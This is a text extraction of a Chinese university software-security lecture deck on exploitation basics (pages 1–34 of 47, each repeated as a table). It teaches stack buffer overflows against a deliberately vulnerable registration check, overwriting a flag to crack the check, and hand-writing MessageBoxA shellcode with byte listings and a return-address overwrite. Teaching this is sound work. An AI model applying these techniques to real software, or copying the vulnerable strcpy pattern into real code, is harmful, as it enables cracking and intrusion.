@@ -1,0 +1,1410 @@
+# 07：第五章 漏洞利用基础.pdf
+共 47 页
+
+
+## 第 1 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
+
+## 第 2 页
+第五章 漏洞利用基础
+q知识点一：漏洞利用概念
+q知识点二：覆盖临接变量示例
+q知识点三：Shellcode代码植入示例
+q知识点四：Shellcode编写
+q知识点五：Shellcode编码
+
+### 表格 1
+
+|  |
+|---|
+| 第五章 漏洞利用基础
+q知识点一：漏洞利用概念
+q知识点二：覆盖临接变量示例
+q知识点三：Shellcode代码植入示例
+q知识点四：Shellcode编写
+q知识点五：Shellcode编码 |
+
+## 第 3 页
+3
+@phantom219
+
+### 表格 1
+
+|  |
+|---|
+| 3
+@phantom219 |
+
+## 第 4 页
+知识点一
+漏洞利用概念
+
+### 表格 1
+
+|  |
+|---|
+| 知识点一
+漏洞利用概念 |
+
+## 第 5 页
+（ ）漏洞利用概念
+1
+漏洞利用（Exploit）是指针对已有的漏洞，根据漏洞的类型和特点而采取相应的技术方案，进行尝试性或
+实质性的攻击。Exploit 的英文意思就是利用，它在黑客眼里就是漏洞利用。有漏洞不一定就有Exploit
+（利用），但是有Exploit就肯定有漏洞。
+假设，刚刚发现了一个Minishare的0Day漏洞。
+Minishare是一款文件共享软件，该0Day漏洞是一个
+缓冲区溢出漏洞，这个漏洞影响之前的所有版本。
+当用户向服务器发送的报文长度过大（超过堆栈边
+界）时就会触发该漏洞。
+得到该漏洞后，可以做点什么呢？善意点的，可以
+对同学或者朋友的电脑搞搞恶作剧，让他的电脑弹
+出个对话框之类的。恶意的话，可以利用这个漏洞
+来向目标机器植入木马，窃听用户个人隐私等。
+5
+https://avd.aliyun.com/detail?id=AVD-2020-13768
+
+### 表格 1
+
+|  |
+|---|
+| （ ）漏洞利用概念
+1
+漏洞利用（Exploit）是指针对已有的漏洞，根据漏洞的类型和特点而采取相应的技术方案，进行尝试性或
+实质性的攻击。Exploit 的英文意思就是利用，它在黑客眼里就是漏洞利用。有漏洞不一定就有Exploit
+（利用），但是有Exploit就肯定有漏洞。
+假设，刚刚发现了一个Minishare的0Day漏洞。
+Minishare是一款文件共享软件，该0Day漏洞是一个
+缓冲区溢出漏洞，这个漏洞影响之前的所有版本。
+当用户向服务器发送的报文长度过大（超过堆栈边
+界）时就会触发该漏洞。
+得到该漏洞后，可以做点什么呢？善意点的，可以
+对同学或者朋友的电脑搞搞恶作剧，让他的电脑弹
+出个对话框之类的。恶意的话，可以利用这个漏洞
+来向目标机器植入木马，窃听用户个人隐私等。
+5
+https://avd.aliyun.com/detail?id=AVD-2020-13768 |
+
+## 第 6 页
+（ ）漏洞利用的手段
+2
+在1996年，Aleph One在Underground发表了著名论文《SMASHING THE STACK FOR FUN AND PROFIT》，
+其中详细描述了Linux系统中栈的结构和如何利用基于栈的缓冲区溢出。
+在这篇具有划时代意义的论文中，Aleph One演示了如何向进程中植入一段用于获得shell的代码，
+并在论文中称这段被植入进程的代码为“shellcode”。
+shell：实际上，shell是一个命令解释器，它解释由用户输入的命令并且把它们送到内核。
+6
+https://idc91.com/ruanjianjiaocheng/4676.html
+
+### 表格 1
+
+|  |
+|---|
+| （ ）漏洞利用的手段
+2
+在1996年，Aleph One在Underground发表了著名论文《SMASHING THE STACK FOR FUN AND PROFIT》，
+其中详细描述了Linux系统中栈的结构和如何利用基于栈的缓冲区溢出。
+在这篇具有划时代意义的论文中，Aleph One演示了如何向进程中植入一段用于获得shell的代码，
+并在论文中称这段被植入进程的代码为“shellcode”。
+shell：实际上，shell是一个命令解释器，它解释由用户输入的命令并且把它们送到内核。
+6
+https://idc91.com/ruanjianjiaocheng/4676.html |
+
+## 第 7 页
+（ ）漏洞利用的手段
+2
+在1996年，Aleph One在Underground发表了著名论文《SMASHING THE STACK FOR FUN AND PROFIT》，
+其中详细描述了Linux系统中栈的结构和如何利用基于栈的缓冲区溢出。
+在这篇具有划时代意义的论文中，Aleph One演示了如何向进程中植入一段用于获得shell的代码，
+并在论文中称这段被植入进程的代码为“shellcode”。
+shellcode：已经表达的是广义上的植入进程的代码，而不是狭义上的仅仅用来获得shell的代码。
+https://medium.com/@kisalnelaka6/demystifying-shellcode-generation-a-guide-for-beginners-e8b536599296
+7 https://www.sentinelone.com/blog/malicious-input-how-hackers-use-shellcode/
+https://www.exploit-db.com/shellcodes
+
+### 表格 1
+
+|  |
+|---|
+| （ ）漏洞利用的手段
+2
+在1996年，Aleph One在Underground发表了著名论文《SMASHING THE STACK FOR FUN AND PROFIT》，
+其中详细描述了Linux系统中栈的结构和如何利用基于栈的缓冲区溢出。
+在这篇具有划时代意义的论文中，Aleph One演示了如何向进程中植入一段用于获得shell的代码，
+并在论文中称这段被植入进程的代码为“shellcode”。
+shellcode：已经表达的是广义上的植入进程的代码，而不是狭义上的仅仅用来获得shell的代码。
+https://medium.com/@kisalnelaka6/demystifying-shellcode-generation-a-guide-for-beginners-e8b536599296
+7 https://www.sentinelone.com/blog/malicious-input-how-hackers-use-shellcode/
+https://www.exploit-db.com/shellcodes |
+
+## 第 8 页
+（ ）漏洞利用的核心
+3
+漏洞利用的核心就是利用程序漏洞去劫持进程的控制权，实现控制流劫持，以便执行植入的shellcode或者
+达到其它的攻击目的。
+当攻击者掌握了被攻击程序的内存错误漏洞后，一般会考虑发
+起控制流劫持攻击。早期的攻击通常采用代码植入的方式，通
+过上载一段代码，将控制转向这段代码执行。在栈溢出漏洞的
+利用过程中，攻击的目的是淹没返回地址，以便劫持进程的控
+制权，让程序跳转去执行shellcode。
+8
+
+### 表格 1
+
+|  |
+|---|
+| （ ）漏洞利用的核心
+3
+漏洞利用的核心就是利用程序漏洞去劫持进程的控制权，实现控制流劫持，以便执行植入的shellcode或者
+达到其它的攻击目的。
+当攻击者掌握了被攻击程序的内存错误漏洞后，一般会考虑发
+起控制流劫持攻击。早期的攻击通常采用代码植入的方式，通
+过上载一段代码，将控制转向这段代码执行。在栈溢出漏洞的
+利用过程中，攻击的目的是淹没返回地址，以便劫持进程的控
+制权，让程序跳转去执行shellcode。
+8 |
+
+## 第 9 页
+（ ） 的结构
+4 Exploit
+要完成攻击，Exploit需要执行shellcode，但Exploit中并不仅是shellcode。
+• Exploit要达到攻击目标，要做的工作更多，比如对应的触发漏洞、将控制权
+转移到shellcode一般均不相同，而且他们通常独立于shellcode的代码。
+• 能实现特定目标的Exploit的有效载荷，称为Payload。
+9
+https://blog.wohin.me/posts/0day-chp03/、https://www.rcesecurity.com/2015/01/slae-custom-rbix-shellcode-encoder-decoder/
+
+### 表格 1
+
+|  |
+|---|
+| （ ） 的结构
+4 Exploit
+要完成攻击，Exploit需要执行shellcode，但Exploit中并不仅是shellcode。
+• Exploit要达到攻击目标，要做的工作更多，比如对应的触发漏洞、将控制权
+转移到shellcode一般均不相同，而且他们通常独立于shellcode的代码。
+• 能实现特定目标的Exploit的有效载荷，称为Payload。
+9
+https://blog.wohin.me/posts/0day-chp03/、https://www.rcesecurity.com/2015/01/slae-custom-rbix-shellcode-encoder-decoder/ |
+
+## 第 10 页
+（ ） 的结构
+4 Exploit
+一个经典的比喻，将漏洞利用过程比作导弹发射的过程：Exploit、payload和shellcode分别是导弹发射装
+置、导弹和弹头。Exploit是导弹发生装置，针对目标发射导弹（payload）；导弹到达目标之后，释放实际
+危害的弹头（类似shellcode）爆炸；导弹除了弹头之外的其余部分用来实现对目标进行定位追踪、对弹头
+引爆等功能，在漏洞利用中，对应payload的非shellcode的部分。
+• Exploit是指利用漏洞进行攻击的动作；
+• Shellcode用来实现具体的功能；
+• Payload除了包含shellcode之外，还需
+要考虑如何触发漏洞并让系统或者程序
+去执行shellcode。
+10
+
+### 表格 1
+
+|  |
+|---|
+| （ ） 的结构
+4 Exploit
+一个经典的比喻，将漏洞利用过程比作导弹发射的过程：Exploit、payload和shellcode分别是导弹发射装
+置、导弹和弹头。Exploit是导弹发生装置，针对目标发射导弹（payload）；导弹到达目标之后，释放实际
+危害的弹头（类似shellcode）爆炸；导弹除了弹头之外的其余部分用来实现对目标进行定位追踪、对弹头
+引爆等功能，在漏洞利用中，对应payload的非shellcode的部分。
+• Exploit是指利用漏洞进行攻击的动作；
+• Shellcode用来实现具体的功能；
+• Payload除了包含shellcode之外，还需
+要考虑如何触发漏洞并让系统或者程序
+去执行shellcode。
+10 |
+
+## 第 11 页
+课堂练习 （单选题 分）
+1 - 1
+Ø 触发漏洞、将控制权转移到目标程序的是？
+shellcode
+A
+exploit
+B
+payload
+C
+vulnerability
+D
+11
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+1 - 1
+Ø 触发漏洞、将控制权转移到目标程序的是？
+shellcode
+A
+exploit
+B
+payload
+C
+vulnerability
+D
+11 |
+
+## 第 12 页
+知识点二
+覆盖临接变量示例
+
+### 表格 1
+
+|  |
+|---|
+| 知识点二
+覆盖临接变量示例 |
+
+## 第 13 页
+（ ）示例
+1
+假设我们已知一个系统的注册机验证过程的漏洞，程序举例如下：
+void main() {
+假设其主程序启动时候
+#include <stdio.h>
+int vFlag = 0;
+要校验注册码：
+#include <windows.h>
+char regcode[1024];
+FILE *fp;
+#define REGCODE "12345678"
+LoadLibrary("user32.dll");
+if (!(fp = fopen("reg.txt", "rw+"))) exit(0);
+int verify(char *code) {
+fscanf(fp, "%s", regcode);
+int flag;
+vFlag = verify(regcode);
+char buffer[44];
+if (vFlag)
+flag = strcmp(REGCODE, code);
+printf("wrong regcode!");
+strcpy(buffer, code);
+else
+return flag;
+printf("passed!");
+}
+fclose(fp);
+}
+13
+
+### 表格 1
+
+|  |
+|---|
+| （ ）示例
+1
+假设我们已知一个系统的注册机验证过程的漏洞，程序举例如下：
+void main() {
+假设其主程序启动时候
+#include <stdio.h>
+int vFlag = 0;
+要校验注册码：
+#include <windows.h>
+char regcode[1024];
+FILE *fp;
+#define REGCODE "12345678"
+LoadLibrary("user32.dll");
+if (!(fp = fopen("reg.txt", "rw+"))) exit(0);
+int verify(char *code) {
+fscanf(fp, "%s", regcode);
+int flag;
+vFlag = verify(regcode);
+char buffer[44];
+if (vFlag)
+flag = strcmp(REGCODE, code);
+printf("wrong regcode!");
+strcpy(buffer, code);
+else
+return flag;
+printf("passed!");
+}
+fclose(fp);
+}
+13 |
+
+## 第 14 页
+（ ） 函数的缓冲区
+2 Verify
+Verify函数的缓冲区为
+44个字节，对应的栈帧
+状态如下图所示：
+14
+
+### 表格 1
+
+|  |
+|---|
+| （ ） 函数的缓冲区
+2 Verify
+Verify函数的缓冲区为
+44个字节，对应的栈帧
+状态如下图所示：
+14 |
+
+## 第 15 页
+（ ）漏洞利用：覆盖临接变量
+3
+利用目标：利用溢出覆盖临接变量，实现控制流劫持，完成软件破解。
+利用这个漏洞，我们可以破解该软件，让注册码无效。
+只需要想法淹没flag状态位，使其变为0即可，则只需要设计：
+buffer（44字节）+1字节（整数0），
+即在reg.txt中写入45个字节，其中最后1个字节为0。
+如果能对reg.txt写入二进制数据，我们利用Ultraedit打开reg.txt，
+并在该文件中写入
+“123412341234123412341234123412341234123412341”。
+需要将最后1个字节由ASCII-1改为全0。
+15
+
+### 表格 1
+
+|  |
+|---|
+| （ ）漏洞利用：覆盖临接变量
+3
+利用目标：利用溢出覆盖临接变量，实现控制流劫持，完成软件破解。
+利用这个漏洞，我们可以破解该软件，让注册码无效。
+只需要想法淹没flag状态位，使其变为0即可，则只需要设计：
+buffer（44字节）+1字节（整数0），
+即在reg.txt中写入45个字节，其中最后1个字节为0。
+如果能对reg.txt写入二进制数据，我们利用Ultraedit打开reg.txt，
+并在该文件中写入
+“123412341234123412341234123412341234123412341”。
+需要将最后1个字节由ASCII-1改为全0。
+15 |
+
+## 第 16 页
+知识点三
+Shellcode代码植入
+
+### 表格 1
+
+|  |
+|---|
+| 知识点三
+Shellcode代码植入 |
+
+## 第 17 页
+（ ）漏洞利用：代码植入
+1
+利用目标：利用溢出覆盖返回地址，转去执行植入的恶意程序。
+精心设计，使得覆盖返回地址转到
+Buffer头部运行植入的代码
+17
+
+### 表格 1
+
+|  |
+|---|
+| （ ）漏洞利用：代码植入
+1
+利用目标：利用溢出覆盖返回地址，转去执行植入的恶意程序。
+精心设计，使得覆盖返回地址转到
+Buffer头部运行植入的代码
+17 |
+
+## 第 18 页
+（ ）基于上述程序，编写 ，完成代码植入
+2 shellcode
+Shellcode往往需要用汇编语言编写，并转换成二进制机器码，其内容和长度经常还会受到很多苛刻限制，
+故开发和调试的难度很高。
+植入代码之前需要做大量的调试工作，例如：
+1. 弄清楚程序有几个输入点，这些输入将最终
+会当作哪个函数的第几个参数读入到内存的
+那一个区域，哪一个输入会造成栈溢出，在
+复制到栈区的时候对这些数据有没有额外的
+限制等；
+2. 调试之后还要计算函数返回地址距离缓冲区
+的偏移并淹没之;
+3. 选择指令的地址, 最终制作出一个有攻击效
+果的“承载”着shellcode的输入字符串。
+18
+
+### 表格 1
+
+|  |
+|---|
+| （ ）基于上述程序，编写 ，完成代码植入
+2 shellcode
+Shellcode往往需要用汇编语言编写，并转换成二进制机器码，其内容和长度经常还会受到很多苛刻限制，
+故开发和调试的难度很高。
+植入代码之前需要做大量的调试工作，例如：
+1. 弄清楚程序有几个输入点，这些输入将最终
+会当作哪个函数的第几个参数读入到内存的
+那一个区域，哪一个输入会造成栈溢出，在
+复制到栈区的时候对这些数据有没有额外的
+限制等；
+2. 调试之后还要计算函数返回地址距离缓冲区
+的偏移并淹没之;
+3. 选择指令的地址, 最终制作出一个有攻击效
+果的“承载”着shellcode的输入字符串。
+18 |
+
+## 第 19 页
+（ ）基于上述程序，编写 ，完成代码植入
+2 shellcode
+目标
+植入一段代码，使其达到可以淹没返回地址，该返回地址
+将执行一个MessageBox函数，弹出窗体。
+为了能淹没返回地址
+为了能淹没返回地址，需要在reg.txt中至少写入：
+buffer（44字节）+flag（4字节）+前EBP值（4字节），
+也就是53-56字节才是要淹没的地址。让程序弹出一个消
+息框只需要调用Windows的API函数MessageBox。
+19
+https://www.educba.com/vba-message-box/
+
+### 表格 1
+
+|  |
+|---|
+| （ ）基于上述程序，编写 ，完成代码植入
+2 shellcode
+目标
+植入一段代码，使其达到可以淹没返回地址，该返回地址
+将执行一个MessageBox函数，弹出窗体。
+为了能淹没返回地址
+为了能淹没返回地址，需要在reg.txt中至少写入：
+buffer（44字节）+flag（4字节）+前EBP值（4字节），
+也就是53-56字节才是要淹没的地址。让程序弹出一个消
+息框只需要调用Windows的API函数MessageBox。
+19
+https://www.educba.com/vba-message-box/ |
+
+### 表格 2
+
+| 目标 |
+|---|
+| 植入一段代码，使其达到可以淹没返回地址，该返回地址
+将执行一个MessageBox函数，弹出窗体。 |
+
+### 表格 3
+
+| 为了能淹没返回地址 |
+|---|
+| 为了能淹没返回地址，需要在reg.txt中至少写入：
+buffer（44字节）+flag（4字节）+前EBP值（4字节），
+也就是53-56字节才是要淹没的地址。让程序弹出一个消
+息框只需要调用Windows的API函数MessageBox。 |
+
+## 第 20 页
+MessageBox
+MSDN对MessageBox函数的解释如下：
+int MessageBox(
+HWND hWnd, // handle to owner window
+LPCTSTR lpText, // text in message box
+LPCTSTR lpCaption, // message box title
+UINT uType // message box style
+);
+• hWind：消息框所属窗口的句柄，如果为NULL，消息框则不属于任何窗口。
+• lpTex：字符串指针，所指字符串会在消息框中显示。
+• lpCaption：字符串指针，所指字符串将成为消息框的标题。
+• uType：消息框的风格（单按钮、多按钮等），NULL代表默认风格。
+我们将写出调用这个API的汇编代码，然后翻译成机器代码，用十六进制编辑工具填入
+reg.txt文件。注意：使用MessageBoxA函数。
+20
+
+### 表格 1
+
+|  |
+|---|
+| MessageBox
+MSDN对MessageBox函数的解释如下：
+int MessageBox(
+HWND hWnd, // handle to owner window
+LPCTSTR lpText, // text in message box
+LPCTSTR lpCaption, // message box title
+UINT uType // message box style
+);
+• hWind：消息框所属窗口的句柄，如果为NULL，消息框则不属于任何窗口。
+• lpTex：字符串指针，所指字符串会在消息框中显示。
+• lpCaption：字符串指针，所指字符串将成为消息框的标题。
+• uType：消息框的风格（单按钮、多按钮等），NULL代表默认风格。
+我们将写出调用这个API的汇编代码，然后翻译成机器代码，用十六进制编辑工具填入
+reg.txt文件。注意：使用MessageBoxA函数。
+20 |
+
+## 第 21 页
+MessageBox
+用汇编语言调用MessageboxA需要三个步骤：
+在调用前需要向栈中按从右向左的顺序压入4
+个参数。为了让植入的机器代码更加简洁明
+了，我们在实验准备中构造漏洞程序的时候
+已经人工加载了user32.dll这个库，所以第
+一步操作不用在汇编语言中考虑。
+在汇编语言中调用这个函数需要获得函数的入口地址。
+装载动态链接库user32.dll。MessageBoxA是动态链接库user32.dll的导
+出函数。虽然大多数有图形化操作界面的程序都已经装载了这个库，但
+是我们用来实验的consol版并没有默认加载它。
+21
+
+### 表格 1
+
+|  |
+|---|
+| MessageBox
+用汇编语言调用MessageboxA需要三个步骤：
+在调用前需要向栈中按从右向左的顺序压入4
+个参数。为了让植入的机器代码更加简洁明
+了，我们在实验准备中构造漏洞程序的时候
+已经人工加载了user32.dll这个库，所以第
+一步操作不用在汇编语言中考虑。
+在汇编语言中调用这个函数需要获得函数的入口地址。
+装载动态链接库user32.dll。MessageBoxA是动态链接库user32.dll的导
+出函数。虽然大多数有图形化操作界面的程序都已经装载了这个库，但
+是我们用来实验的consol版并没有默认加载它。
+21 |
+
+## 第 22 页
+第一步：获取函数入口地址
+获取函数入口地址：MessageBoxA的入口地址可以通过user32.dll在系统中加载的基址和
+MessageBoxA在库中的偏移相加得到。可以使用VC6.0自带的小工具“Dependency
+Walker”获得这些信息，如下图所示。
+0x77D507EA
+22
+
+### 表格 1
+
+|  |
+|---|
+| 第一步：获取函数入口地址
+获取函数入口地址：MessageBoxA的入口地址可以通过user32.dll在系统中加载的基址和
+MessageBoxA在库中的偏移相加得到。可以使用VC6.0自带的小工具“Dependency
+Walker”获得这些信息，如下图所示。
+0x77D507EA
+22 |
+
+## 第 23 页
+第一步：获取函数入口地址
+使用代码来获取相关函数地址：在C/C++语言中，GetProcAddress函数检索指定的动态链
+接库（DLL）中的输出库函数地址。如果函数调用成功，返回值是DLL中的输出函数地址。
+函数原型如下：FARPROC GetProcAddress( HMODULE hModule, LPCSTR);
+Ø 参数hModule包含此函数的DLL模块的句柄。LoadLibrary、AfxLoadLibrary或者
+GetModuleHandle函数可以返回此句柄。
+Ø 参数lpProcName是包含函数名的以NULL结尾的字符串，或者指定函数的序数值。
+Ø FARPROC是一个4字节指针，指向一个函数的内存地址，GetProcAddress的返回类
+型就是FARPROC。如果你要存放这个地址，可以声明以一个FARPROC变量来存放。
+23
+
+### 表格 1
+
+|  |
+|---|
+| 第一步：获取函数入口地址
+使用代码来获取相关函数地址：在C/C++语言中，GetProcAddress函数检索指定的动态链
+接库（DLL）中的输出库函数地址。如果函数调用成功，返回值是DLL中的输出函数地址。
+函数原型如下：FARPROC GetProcAddress( HMODULE hModule, LPCSTR);
+Ø 参数hModule包含此函数的DLL模块的句柄。LoadLibrary、AfxLoadLibrary或者
+GetModuleHandle函数可以返回此句柄。
+Ø 参数lpProcName是包含函数名的以NULL结尾的字符串，或者指定函数的序数值。
+Ø FARPROC是一个4字节指针，指向一个函数的内存地址，GetProcAddress的返回类
+型就是FARPROC。如果你要存放这个地址，可以声明以一个FARPROC变量来存放。
+23 |
+
+## 第 24 页
+第一步：获取函数入口地址
+#include <windows.h>
+#include <stdio.h>
+int main() {
+运行左侧代码，可以得到
+HINSTANCE LibHandle;
+FARPROC ProcAdd;
+入口地址：0x77D507EA
+LibHandle = LoadLibrary("user32");
+//获取user32.dll的地址
+printf("user32 = 0x%x \n", LibHandle);
+//获取MessageBoxA的地址
+ProcAdd = (FARPROC) GetProcAddress(LibHandle, "MessageBoxA");
+printf("MessageBoxA = 0x%x \n", ProcAdd);
+getchar();
+return 0;
+}
+24
+
+### 表格 1
+
+|  |
+|---|
+| 第一步：获取函数入口地址
+#include <windows.h>
+#include <stdio.h>
+int main() {
+运行左侧代码，可以得到
+HINSTANCE LibHandle;
+FARPROC ProcAdd;
+入口地址：0x77D507EA
+LibHandle = LoadLibrary("user32");
+//获取user32.dll的地址
+printf("user32 = 0x%x \n", LibHandle);
+//获取MessageBoxA的地址
+ProcAdd = (FARPROC) GetProcAddress(LibHandle, "MessageBoxA");
+printf("MessageBoxA = 0x%x \n", ProcAdd);
+getchar();
+return 0;
+}
+24 |
+
+## 第 25 页
+第二步：编写函数调用的汇编代码
+编写函数调用的汇编代码：先把字符串“westwest”压入栈区，消息框的文本和标题都显
+示为“westwest”，只要重复压入指向这个字符串的指针即可；第1个和第4个参数这里都
+将设置为NULL。
+机器代码（十六进制） 汇编指令 注释
+33 DB XOR EBX,EBX 将EBX的值设置为0
+53 PUSH EBX 将EBX的值入栈
+68 77 65 73 74 PUSH 74736577 将字符串west入栈
+68 77 65 73 74 PUSH 74736577 将字符串west入栈
+8B C4 MOV EAX,ESP 将栈顶指针存入EAX（栈顶指针的值就是字符串的首地址）
+53 PUSH EBX 入栈Messagebox的参数-类型
+50 PUSH EAX 入栈Messagebox的参数-标题
+50 PUSH EAX 入栈Messagebox的参数-消息
+53 PUSH EBX 入栈Messagebox的参数-句柄
+B8 EA 07 D5 77 MOV EAX, 0x77D507EA 调用MessageBoxA函数，注意，每个机器的该函数的入口
+FF D0 CALL EAX 地址不同，请按实际值写入。
+25
+
+### 表格 1
+
+|  |  |  |  |
+|---|---|---|---|
+|  | 第二步：编写函数调用的汇编代码
+编写函数调用的汇编代码：先把字符串“westwest”压入栈区，消息框的文本和标题都显
+示为“westwest”，只要重复压入指向这个字符串的指针即可；第1个和第4个参数这里都
+将设置为NULL。 |  |  |
+|  | 机器代码（十六进制） | 汇编指令 | 注释 |
+|  | 33 DB | XOR EBX,EBX | 将EBX的值设置为0 |
+|  | 53 | PUSH EBX | 将EBX的值入栈 |
+|  | 68 77 65 73 74 | PUSH 74736577 | 将字符串west入栈 |
+|  | 68 77 65 73 74 | PUSH 74736577 | 将字符串west入栈 |
+|  | 8B C4 | MOV EAX,ESP | 将栈顶指针存入EAX（栈顶指针的值就是字符串的首地址） |
+|  | 53 | PUSH EBX | 入栈Messagebox的参数-类型 |
+|  | 50 | PUSH EAX | 入栈Messagebox的参数-标题 |
+|  | 50 | PUSH EAX | 入栈Messagebox的参数-消息 |
+|  | 53 | PUSH EBX | 入栈Messagebox的参数-句柄 |
+|  | B8 EA 07 D5 77 | MOV EAX, 0x77D507EA | 调用MessageBoxA函数，注意，每个机器的该函数的入口
+地址不同，请按实际值写入。
+25 |
+|  | FF D0 | CALL EAX |  |
+|  |  |  |  |
+
+## 第 26 页
+第三步：注入 代码
+Shellcode
+得到的shellcode为：33 DB 53 68 77 65 73 74 68 77 65 73 74 8B C4 53
+50 50 53 B8 EA 07 D5 77 FF D0。
+将这段shellcode写入reg.txt文件，且在返回地址处写buffer的地址。
+Buffer的地址可以通过OllyDbg来查看得到，也可以通过VC6的转到反汇编方
+式来得到：0012FAF0。
+26
+
+### 表格 1
+
+|  |
+|---|
+| 第三步：注入 代码
+Shellcode
+得到的shellcode为：33 DB 53 68 77 65 73 74 68 77 65 73 74 8B C4 53
+50 50 53 B8 EA 07 D5 77 FF D0。
+将这段shellcode写入reg.txt文件，且在返回地址处写buffer的地址。
+Buffer的地址可以通过OllyDbg来查看得到，也可以通过VC6的转到反汇编方
+式来得到：0012FAF0。
+26 |
+
+## 第 27 页
+Windows XP下静态API的地址是准的，Windows XP之后增加了ASLR保护机制，地址就不准，
+就得动态获取了。利用地址定位技术或者通用型Shellcode编写可以解决这个问题。
+27
+https://www.daniloaz.com/en/differences-between-aslr-kaslr-and-karl/
+https://bbs.kanxue.com/thread-276757.htm
+
+### 表格 1
+
+|  |
+|---|
+| Windows XP下静态API的地址是准的，Windows XP之后增加了ASLR保护机制，地址就不准，
+就得动态获取了。利用地址定位技术或者通用型Shellcode编写可以解决这个问题。
+27
+https://www.daniloaz.com/en/differences-between-aslr-kaslr-and-karl/
+https://bbs.kanxue.com/thread-276757.htm |
+
+## 第 28 页
+知识点四
+Shellcode编写
+
+### 表格 1
+
+|  |
+|---|
+| 知识点四
+Shellcode编写 |
+
+## 第 29 页
+（ ） 编写的难点
+1 Shellcode
+由于漏洞发现者在漏洞发现之初并不会给出完整Shellcode，因此掌握Shellcode编写技术
+就显得尤为重要。但是，要编写Shellcode存在很多难点：
+• 对一些特定字符需要转码。比 • 函数API的定位很困难。比如，在
+如，对于strcpy等函数造成的缓 Windows系统下，系统调用多数都是
+冲区溢出，会认为NULL是字符串 封装在高级API中来调用的，而且不
+的终结，所以shellcode中不能 同的Service Pack或版本的操作系
+有NULL，如果有需要则要进行变 统其API都可能有所改动，所以不可
+通或编码。 能直接调用。因此，需要采用动态
+的方法获取API地址。
+29
+
+### 表格 1
+
+|  |
+|---|
+| （ ） 编写的难点
+1 Shellcode
+由于漏洞发现者在漏洞发现之初并不会给出完整Shellcode，因此掌握Shellcode编写技术
+就显得尤为重要。但是，要编写Shellcode存在很多难点：
+• 对一些特定字符需要转码。比 • 函数API的定位很困难。比如，在
+如，对于strcpy等函数造成的缓 Windows系统下，系统调用多数都是
+冲区溢出，会认为NULL是字符串 封装在高级API中来调用的，而且不
+的终结，所以shellcode中不能 同的Service Pack或版本的操作系
+有NULL，如果有需要则要进行变 统其API都可能有所改动，所以不可
+通或编码。 能直接调用。因此，需要采用动态
+的方法获取API地址。
+29 |
+
+## 第 30 页
+（ ）简单的编写 的方法
+2 Shellcode
+一种简单的编写Shellcode的方法的步骤如下：
+第一步：用c语言书写要执行的Shellcode
+使用VC6编写程序如下：
+#include <stdio.h>
+#include <windows.h>
+void main() {
+MessageBox(NULL, NULL, NULL, 0);
+return;
+}
+30
+
+### 表格 1
+
+|  |
+|---|
+| （ ）简单的编写 的方法
+2 Shellcode
+一种简单的编写Shellcode的方法的步骤如下：
+第一步：用c语言书写要执行的Shellcode
+使用VC6编写程序如下：
+#include <stdio.h>
+#include <windows.h>
+void main() {
+MessageBox(NULL, NULL, NULL, 0);
+return;
+}
+30 |
+
+## 第 31 页
+（ ）简单的编写 的方法
+2 Shellcode
+一种简单的编写Shellcode的方法的步骤如下：
+第二步 换成对应的汇编代码
+利用调试功能，找到其对应的汇编代码：
+直接得到的汇编语言通常需要进
+行再加工。对于push 0而言，可
+以通过上述的xor ebx ebx之后
+执行push ebx来实现。
+31
+
+### 表格 1
+
+|  |
+|---|
+| （ ）简单的编写 的方法
+2 Shellcode
+一种简单的编写Shellcode的方法的步骤如下：
+第二步 换成对应的汇编代码
+利用调试功能，找到其对应的汇编代码：
+直接得到的汇编语言通常需要进
+行再加工。对于push 0而言，可
+以通过上述的xor ebx ebx之后
+执行push ebx来实现。
+31 |
+
+## 第 32 页
+在工程中编写汇编语言如下：
+#include <stdio.h>
+#include <windows.h>
+void main() {
+LoadLibrary(“user32.dll”); //加载user32.dll
+_asm
+{
+xor ebx, ebx
+push ebx //push 0，push 0的机器代码会出现一个字节的0，对于直接利用需要解决
+字节为0的问题，因此转换为push ebx
+push ebx
+push ebx
+push ebx
+mov eax, 77d507eah // 77d507eah是MessageBox函数在系统中的地址
+call eax
+}
+return;
+}
+32
+
+### 表格 1
+
+|  |
+|---|
+| 在工程中编写汇编语言如下：
+#include <stdio.h>
+#include <windows.h>
+void main() {
+LoadLibrary(“user32.dll”); //加载user32.dll
+_asm
+{
+xor ebx, ebx
+push ebx //push 0，push 0的机器代码会出现一个字节的0，对于直接利用需要解决
+字节为0的问题，因此转换为push ebx
+push ebx
+push ebx
+push ebx
+mov eax, 77d507eah // 77d507eah是MessageBox函数在系统中的地址
+call eax
+}
+return;
+}
+32 |
+
+## 第 33 页
+（ ）简单的编写 的方法
+2 Shellcode
+一种简单的编写Shellcode的方法的步骤如下：
+第三步 根据汇编代码，找到对应地址中的机器码
+在汇编第一行代码处打断点，利用调试定
+位具体内存中的地址：
+这样，在Memory窗口就可以找到
+对应的机器码：33 DB 53 53 53
+53 B8 EA 07 D5 77 FF D0。
+33
+
+### 表格 1
+
+|  |
+|---|
+| （ ）简单的编写 的方法
+2 Shellcode
+一种简单的编写Shellcode的方法的步骤如下：
+第三步 根据汇编代码，找到对应地址中的机器码
+在汇编第一行代码处打断点，利用调试定
+位具体内存中的地址：
+这样，在Memory窗口就可以找到
+对应的机器码：33 DB 53 53 53
+53 B8 EA 07 D5 77 FF D0。
+33 |
+
+## 第 34 页
+接下来就可以利用这个Shellcode来实现漏洞的利用了，一个VC6测试程序如下：
+#include <stdio.h>
+#include <windows.h>
+char ourshellcode[] =
+"\x33\xDB\x53\x53\x53\x53\xB8\xEA\x07\xD5\x77\xFF\xD0";
+void main() {
+LoadLibrary("user32.dll");
+int ret (4B) (int *)(&ret+0)
+int *ret;
+EBP (int *)(&ret+1)
+ret = (int *) &ret + 2;
+返回地址 (int *)(&ret+2)
+(*ret) = (int) ourshellcode;
+return;
+}
+34
+
+### 表格 1
+
+|  |
+|---|
+| 接下来就可以利用这个Shellcode来实现漏洞的利用了，一个VC6测试程序如下：
+#include <stdio.h>
+#include <windows.h>
+char ourshellcode[] =
+"\x33\xDB\x53\x53\x53\x53\xB8\xEA\x07\xD5\x77\xFF\xD0";
+void main() {
+LoadLibrary("user32.dll");
+int ret (4B) (int *)(&ret+0)
+int *ret;
+EBP (int *)(&ret+1)
+ret = (int *) &ret + 2;
+返回地址 (int *)(&ret+2)
+(*ret) = (int) ourshellcode;
+return;
+}
+34 |
+
